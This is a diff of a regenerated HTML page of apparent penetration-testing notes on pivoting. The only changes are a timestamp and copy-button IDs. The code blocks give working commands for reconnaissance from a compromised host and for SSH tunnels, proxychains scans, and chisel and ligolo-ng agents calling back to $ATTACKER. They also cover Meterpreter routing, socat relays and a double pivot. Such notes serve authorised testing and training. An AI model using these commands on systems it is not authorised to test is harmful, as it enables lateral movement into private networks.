@@ -3,7 +3,7 @@
 "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd">
 <html xmlns="http://www.w3.org/1999/xhtml" lang="en" xml:lang="en">
 <head>
-<!-- 2026-12-02 Wed 21:45 -->
+<!-- 2026-12-07 Mon 09:53 -->
 <meta http-equiv="Content-Type" content="text/html;charset=utf-8" />
 <meta name="viewport" content="width=device-width, initial-scale=1" />
 <title>Pivoting</title>
@@ -909,11 +909,11 @@ Before pivoting, confirm what the compromised host can see:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_fa15e53a6d8b4e5ab00fc45bdd349c2a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ec9c5e2a100847e1b85f3806a3062b46>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_fa15e53a6d8b4e5ab00fc45bdd349c2a=document.querySelector('button[name=btn_fa15e53a6d8b4e5ab00fc45bdd349c2a]');
-copyBtnbtn_fa15e53a6d8b4e5ab00fc45bdd349c2a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Linux\nip a                              # network interfaces and subnets\nip route                          # routing table\ncat /etc/hosts\n\n# Windows\nipconfig /all\nroute print\ntype C:\\Windows\\System32\\drivers\\etc\\hosts\n\n# Scan internal subnet from compromised host\n# Upload nmap or use built-in tools\nfor i in $(seq 1 254); do ping -c1 -W1 192.168.1.$i & done | grep \"bytes from\"\n`);copyBtnbtn_fa15e53a6d8b4e5ab00fc45bdd349c2a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_fa15e53a6d8b4e5ab00fc45bdd349c2a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ec9c5e2a100847e1b85f3806a3062b46=document.querySelector('button[name=btn_ec9c5e2a100847e1b85f3806a3062b46]');
+copyBtnbtn_ec9c5e2a100847e1b85f3806a3062b46.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Linux\nip a                              # network interfaces and subnets\nip route                          # routing table\ncat /etc/hosts\n\n# Windows\nipconfig /all\nroute print\ntype C:\\Windows\\System32\\drivers\\etc\\hosts\n\n# Scan internal subnet from compromised host\n# Upload nmap or use built-in tools\nfor i in $(seq 1 254); do ping -c1 -W1 192.168.1.$i & done | grep \"bytes from\"\n`);copyBtnbtn_ec9c5e2a100847e1b85f3806a3062b46.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ec9c5e2a100847e1b85f3806a3062b46.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -945,11 +945,11 @@ Requires SSH access to the compromised host.
 <h3 id="orgbed33cb">Dynamic — SOCKS proxy (most flexible)</h3>
 <div class="outline-text-3" id="text-orgbed33cb">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_4aa9735fced54168ad325b7c052cf7fb>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_4010441926344e3e8a001ba8986d2ec6>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_4aa9735fced54168ad325b7c052cf7fb=document.querySelector('button[name=btn_4aa9735fced54168ad325b7c052cf7fb]');
-copyBtnbtn_4aa9735fced54168ad325b7c052cf7fb.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# All traffic through SOCKS5 on localhost:1080\nssh -D 1080 -N user@$PIVOT\n\n# Route tools through proxy\nproxychains nmap -sT -Pn 192.168.1.0/24\nproxychains curl http://192.168.1.50\nproxychains firefox\n`);copyBtnbtn_4aa9735fced54168ad325b7c052cf7fb.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_4aa9735fced54168ad325b7c052cf7fb.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_4010441926344e3e8a001ba8986d2ec6=document.querySelector('button[name=btn_4010441926344e3e8a001ba8986d2ec6]');
+copyBtnbtn_4010441926344e3e8a001ba8986d2ec6.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# All traffic through SOCKS5 on localhost:1080\nssh -D 1080 -N user@$PIVOT\n\n# Route tools through proxy\nproxychains nmap -sT -Pn 192.168.1.0/24\nproxychains curl http://192.168.1.50\nproxychains firefox\n`);copyBtnbtn_4010441926344e3e8a001ba8986d2ec6.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_4010441926344e3e8a001ba8986d2ec6.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -966,7 +966,7 @@ proxychains firefox
 <p>
 Configure <code>/etc/proxychains.conf</code>:
 </p>
-<pre class="example" id="org7b48f65">
+<pre class="example" id="org2aa16df">
 socks5 127.0.0.1 1080
 </pre>
 </div>
@@ -975,11 +975,11 @@ socks5 127.0.0.1 1080
 <h3 id="org221a064">Local — forward a specific internal port</h3>
 <div class="outline-text-3" id="text-org221a064">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_fb17e95c51d74805b02658b9f08119c0>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_88af44a984be4236ae25334601867aee>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_fb17e95c51d74805b02658b9f08119c0=document.querySelector('button[name=btn_fb17e95c51d74805b02658b9f08119c0]');
-copyBtnbtn_fb17e95c51d74805b02658b9f08119c0.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Access internal RDP (192.168.1.10:3389) via localhost:3389\nssh -L 3389:192.168.1.10:3389 -N user@$PIVOT\nrdesktop localhost:3389\n`);copyBtnbtn_fb17e95c51d74805b02658b9f08119c0.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_fb17e95c51d74805b02658b9f08119c0.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_88af44a984be4236ae25334601867aee=document.querySelector('button[name=btn_88af44a984be4236ae25334601867aee]');
+copyBtnbtn_88af44a984be4236ae25334601867aee.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Access internal RDP (192.168.1.10:3389) via localhost:3389\nssh -L 3389:192.168.1.10:3389 -N user@$PIVOT\nrdesktop localhost:3389\n`);copyBtnbtn_88af44a984be4236ae25334601867aee.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_88af44a984be4236ae25334601867aee.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -994,11 +994,11 @@ rdesktop localhost:3389
 <h3 id="orge82aa49">Remote — expose attacker port through pivot (reverse tunnel)</h3>
 <div class="outline-text-3" id="text-orge82aa49">
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_12cb7d45c7524a98aa88f7a3a9fb7b48>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8b1a4cf967a94dbaa93de53df67d11fa>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_12cb7d45c7524a98aa88f7a3a9fb7b48=document.querySelector('button[name=btn_12cb7d45c7524a98aa88f7a3a9fb7b48]');
-copyBtnbtn_12cb7d45c7524a98aa88f7a3a9fb7b48.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Forward pivot's port 8080 back to attacker's port 80\n# Run on attacker\nssh -R 8080:localhost:80 user@$PIVOT\n# Now requests to pivot:8080 reach attacker:80\n`);copyBtnbtn_12cb7d45c7524a98aa88f7a3a9fb7b48.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_12cb7d45c7524a98aa88f7a3a9fb7b48.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_8b1a4cf967a94dbaa93de53df67d11fa=document.querySelector('button[name=btn_8b1a4cf967a94dbaa93de53df67d11fa]');
+copyBtnbtn_8b1a4cf967a94dbaa93de53df67d11fa.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Forward pivot's port 8080 back to attacker's port 80\n# Run on attacker\nssh -R 8080:localhost:80 user@$PIVOT\n# Now requests to pivot:8080 reach attacker:80\n`);copyBtnbtn_8b1a4cf967a94dbaa93de53df67d11fa.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8b1a4cf967a94dbaa93de53df67d11fa.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1020,11 +1020,11 @@ SSH access to the pivot at all, only command execution.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_e6e74052ae884386ad64d45dd7929ee2>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_7f36edd949034eedb123032de5380c87>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_e6e74052ae884386ad64d45dd7929ee2=document.querySelector('button[name=btn_e6e74052ae884386ad64d45dd7929ee2]');
-copyBtnbtn_e6e74052ae884386ad64d45dd7929ee2.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Attacker — start server\n./chisel server -p 8000 --reverse\n\n# Pivot — connect back and expose SOCKS proxy\n./chisel client $ATTACKER:8000 R:socks\n\n# Pivot — expose specific internal port\n./chisel client $ATTACKER:8000 R:3389:192.168.1.10:3389\n`);copyBtnbtn_e6e74052ae884386ad64d45dd7929ee2.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_e6e74052ae884386ad64d45dd7929ee2.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_7f36edd949034eedb123032de5380c87=document.querySelector('button[name=btn_7f36edd949034eedb123032de5380c87]');
+copyBtnbtn_7f36edd949034eedb123032de5380c87.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Attacker — start server\n./chisel server -p 8000 --reverse\n\n# Pivot — connect back and expose SOCKS proxy\n./chisel client $ATTACKER:8000 R:socks\n\n# Pivot — expose specific internal port\n./chisel client $ATTACKER:8000 R:3389:192.168.1.10:3389\n`);copyBtnbtn_7f36edd949034eedb123032de5380c87.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_7f36edd949034eedb123032de5380c87.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1047,11 +1047,11 @@ clients per port:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_0a7e7300e92c4a41b81ad47507c98530>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_4485e865267f4ed999a521cfbcf0f930>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_0a7e7300e92c4a41b81ad47507c98530=document.querySelector('button[name=btn_0a7e7300e92c4a41b81ad47507c98530]');
-copyBtnbtn_0a7e7300e92c4a41b81ad47507c98530.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`./chisel client $ATTACKER:8000 \\\n  R:8080:127.0.0.1:8080 \\\n  R:9000:127.0.0.1:9000\n`);copyBtnbtn_0a7e7300e92c4a41b81ad47507c98530.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_0a7e7300e92c4a41b81ad47507c98530.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_4485e865267f4ed999a521cfbcf0f930=document.querySelector('button[name=btn_4485e865267f4ed999a521cfbcf0f930]');
+copyBtnbtn_4485e865267f4ed999a521cfbcf0f930.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`./chisel client $ATTACKER:8000 \\\n  R:8080:127.0.0.1:8080 \\\n  R:9000:127.0.0.1:9000\n`);copyBtnbtn_4485e865267f4ed999a521cfbcf0f930.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_4485e865267f4ed999a521cfbcf0f930.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1076,11 +1076,11 @@ interface on the attacker — tools run without proxychains.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_8372e94f9cad41189d96c6b4632c4f2e>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_4b86ad5503a6438d93db8743c28161ad>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_8372e94f9cad41189d96c6b4632c4f2e=document.querySelector('button[name=btn_8372e94f9cad41189d96c6b4632c4f2e]');
-copyBtnbtn_8372e94f9cad41189d96c6b4632c4f2e.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Attacker\n./proxy -selfcert -laddr 0.0.0.0:11601\n\n# Pivot (agent — transfer and run)\n./agent -connect $ATTACKER:11601 -ignore-cert\n\n# In ligolo-ng console\n>> session                        # select the agent session\n>> ifconfig                       # view pivot's interfaces\n>> start                          # start tunnel\n\n# Add route on attacker\nsudo ip route add 192.168.1.0/24 dev ligolo\n`);copyBtnbtn_8372e94f9cad41189d96c6b4632c4f2e.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_8372e94f9cad41189d96c6b4632c4f2e.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_4b86ad5503a6438d93db8743c28161ad=document.querySelector('button[name=btn_4b86ad5503a6438d93db8743c28161ad]');
+copyBtnbtn_4b86ad5503a6438d93db8743c28161ad.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Attacker\n./proxy -selfcert -laddr 0.0.0.0:11601\n\n# Pivot (agent — transfer and run)\n./agent -connect $ATTACKER:11601 -ignore-cert\n\n# In ligolo-ng console\n>> session                        # select the agent session\n>> ifconfig                       # view pivot's interfaces\n>> start                          # start tunnel\n\n# Add route on attacker\nsudo ip route add 192.168.1.0/24 dev ligolo\n`);copyBtnbtn_4b86ad5503a6438d93db8743c28161ad.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_4b86ad5503a6438d93db8743c28161ad.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1109,11 +1109,11 @@ Use when you have a Meterpreter session on the pivot.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_41834d2d837a4c5da493e12c03547e5a>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_76847a4d9fca49608c81a5881cf209bd>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_41834d2d837a4c5da493e12c03547e5a=document.querySelector('button[name=btn_41834d2d837a4c5da493e12c03547e5a]');
-copyBtnbtn_41834d2d837a4c5da493e12c03547e5a.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# In meterpreter session\nrun autoroute -s 192.168.1.0/24\n\n# Background the session then use auxiliary/server/socks_proxy\nuse auxiliary/server/socks_proxy\nset VERSION 5\nset SRVPORT 1080\nrun -j\n\n# Route tools through proxychains\n`);copyBtnbtn_41834d2d837a4c5da493e12c03547e5a.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_41834d2d837a4c5da493e12c03547e5a.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_76847a4d9fca49608c81a5881cf209bd=document.querySelector('button[name=btn_76847a4d9fca49608c81a5881cf209bd]');
+copyBtnbtn_76847a4d9fca49608c81a5881cf209bd.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# In meterpreter session\nrun autoroute -s 192.168.1.0/24\n\n# Background the session then use auxiliary/server/socks_proxy\nuse auxiliary/server/socks_proxy\nset VERSION 5\nset SRVPORT 1080\nrun -j\n\n# Route tools through proxychains\n`);copyBtnbtn_76847a4d9fca49608c81a5881cf209bd.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_76847a4d9fca49608c81a5881cf209bd.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1139,11 +1139,11 @@ Useful when you have command execution but no interactive shell.
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_c3fe2ddcbf2f4ce183285344e8bf4963>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_d8f6514b33af457cae4759b2059bda03>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_c3fe2ddcbf2f4ce183285344e8bf4963=document.querySelector('button[name=btn_c3fe2ddcbf2f4ce183285344e8bf4963]');
-copyBtnbtn_c3fe2ddcbf2f4ce183285344e8bf4963.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Forward all traffic hitting pivot:8080 to internal host:80\nsocat TCP-LISTEN:8080,fork TCP:192.168.1.50:80\n\n# On Windows (if socat available)\nsocat TCP-LISTEN:8080,fork TCP:192.168.1.50:80\n`);copyBtnbtn_c3fe2ddcbf2f4ce183285344e8bf4963.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_c3fe2ddcbf2f4ce183285344e8bf4963.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_d8f6514b33af457cae4759b2059bda03=document.querySelector('button[name=btn_d8f6514b33af457cae4759b2059bda03]');
+copyBtnbtn_d8f6514b33af457cae4759b2059bda03.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Forward all traffic hitting pivot:8080 to internal host:80\nsocat TCP-LISTEN:8080,fork TCP:192.168.1.50:80\n\n# On Windows (if socat available)\nsocat TCP-LISTEN:8080,fork TCP:192.168.1.50:80\n`);copyBtnbtn_d8f6514b33af457cae4759b2059bda03.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_d8f6514b33af457cae4759b2059bda03.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
@@ -1164,11 +1164,11 @@ Reaching a third network through two hops:
 </p>
 
 <div class='org-src-wrapper'>
-<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_58868643b52f4d4d9c507d21dbdc7ce9>&#10697;</button>
+<div class='org-src-bar'><span class='srcLangLabel'>SHELL</span><button class='copyBtn' name=btn_ffe38422a52844829800444cf2e7a6b2>&#10697;</button>
 <script type='text/javascript'>
-var copyBtnbtn_58868643b52f4d4d9c507d21dbdc7ce9=document.querySelector('button[name=btn_58868643b52f4d4d9c507d21dbdc7ce9]');
-copyBtnbtn_58868643b52f4d4d9c507d21dbdc7ce9.addEventListener('click', function(event) {
-let res = copyTextToClipboard(`# Pivot 1 (internet-facing): $PIVOT1\n# Pivot 2 (internal): 192.168.1.10\n# Target network: 10.10.10.0/24\n\n# Step 1 — tunnel to PIVOT1\nssh -D 1080 -N user@$PIVOT1\n\n# Step 2 — through proxychains, set up Chisel on PIVOT1 to reach PIVOT2\nproxychains ./chisel server -p 8001 --reverse    # on PIVOT1\n./chisel client $PIVOT1:8001 R:1081:socks        # on PIVOT2 via proxychains\n\n# Update proxychains to chain both proxies\n# socks5 127.0.0.1 1080\n# socks5 127.0.0.1 1081\n`);copyBtnbtn_58868643b52f4d4d9c507d21dbdc7ce9.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_58868643b52f4d4d9c507d21dbdc7ce9.innerHTML = '&#10697;'}, 3000);
+var copyBtnbtn_ffe38422a52844829800444cf2e7a6b2=document.querySelector('button[name=btn_ffe38422a52844829800444cf2e7a6b2]');
+copyBtnbtn_ffe38422a52844829800444cf2e7a6b2.addEventListener('click', function(event) {
+let res = copyTextToClipboard(`# Pivot 1 (internet-facing): $PIVOT1\n# Pivot 2 (internal): 192.168.1.10\n# Target network: 10.10.10.0/24\n\n# Step 1 — tunnel to PIVOT1\nssh -D 1080 -N user@$PIVOT1\n\n# Step 2 — through proxychains, set up Chisel on PIVOT1 to reach PIVOT2\nproxychains ./chisel server -p 8001 --reverse    # on PIVOT1\n./chisel client $PIVOT1:8001 R:1081:socks        # on PIVOT2 via proxychains\n\n# Update proxychains to chain both proxies\n# socks5 127.0.0.1 1080\n# socks5 127.0.0.1 1081\n`);copyBtnbtn_ffe38422a52844829800444cf2e7a6b2.innerHTML = res ? '&#10003;' : 'error';setTimeout(() => { copyBtnbtn_ffe38422a52844829800444cf2e7a6b2.innerHTML = '&#10697;'}, 3000);
 });
 </script>
 </div><div class="org-src-container">
